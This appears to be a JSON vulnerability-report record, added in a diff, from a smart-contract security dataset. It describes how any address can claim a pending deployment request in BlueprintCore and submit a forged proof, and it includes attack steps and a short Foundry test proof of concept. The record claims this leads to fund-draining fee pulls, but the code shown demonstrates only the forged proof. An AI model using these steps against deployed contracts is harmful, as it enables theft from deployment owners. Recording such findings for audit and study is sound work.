@@ -1,0 +1,42 @@
+{
+ "report_id": "9016",
+ "claimed_severity": "High",
+ "title": "Improper validation in submitProofOfDeployment lets attackers forge deployment proofs and drain protocol funds",
+ "target_contracts": [
+  "BlueprintCore"
+ ],
+ "target_functions": [
+  "submitProofOfDeployment",
+  "submitDeploymentRequest",
+  "updateWorkerDeploymentConfig",
+  "createProjectIDAndDeploymentRequest",
+  "createProjectIDAndPrivateDeploymentRequest"
+ ],
+ "preconditions": [
+  "A deployment request exists for a project in Status.Issued (created via createProjectIDAndDeploymentRequest or createProjectIDAndPrivateDeploymentRequest)",
+  "The attacker can call the permissionless submitDeploymentRequest to claim the request and become deployWorkerAddr"
+ ],
+ "attacker_capabilities": [
+  "any EOA with gas",
+  "no tokens, whitelist status, or NFT ownership required",
+  "ability to call permissionless submitDeploymentRequest"
+ ],
+ "attack_steps": [
+  "Attacker observes or creates a pending deployment request requestID for a project",
+  "Attacker calls submitDeploymentRequest(projectId, requestID), becoming requestDeploymentStatus[requestID].deployWorkerAddr with status Status.Pickup",
+  "Attacker calls submitProofOfDeployment(projectId, requestID, \"forged-proof\"); the deployWorkerAddr == msg.sender check passes, the proof is stored verbatim, and status becomes Status.GeneratedProof",
+  "Attacker chains the forged GeneratedProof state into the fee-bearing updateWorkerDeploymentConfig flow to trigger repeated payment pulls against the deployment owner's approved balance"
+ ],
+ "claimed_impact": "Any address can forge deployment proofs and drive requests into the trusted GeneratedProof state, corrupting deployment records and enabling fee-bearing config updates that drain funds from deployment owners and the protocol.",
+ "impact_type": "fund_loss",
+ "has_coded_poc": true,
+ "coded_poc": "// test/BlueprintV5.t.sol\nfunction testForgeDeploymentProof() public {\n    bytes32 requestID = blueprint.createProjectIDAndDeploymentRequest(\n        projectId, \"base64Proposal\", \"https://server.example\"\n    );\n\n    address attacker = address(0xBEEF);\n\n    // Attacker claims the pending request (permissionless)\n    vm.prank(attacker);\n    blueprint.submitDeploymentRequest(projectId, requestID);\n\n    // Attacker submits an arbitrary, unvalidated proof\n    vm.prank(attacker);\n    blueprint.submitProofOfDeployment(projectId, requestID, \"forged-proof\");\n\n    assertEq(blueprint.getDeploymentProof(requestID), \"forged-proof\");\n}",
+ "report_functions": [
+  "createProjectIDAndDeploymentRequest",
+  "createProjectIDAndPrivateDeploymentRequest",
+  "getDeploymentProof",
+  "submitDeploymentRequest",
+  "submitProofOfDeployment",
+  "updateWorkerDeploymentConfig"
+ ]
+}
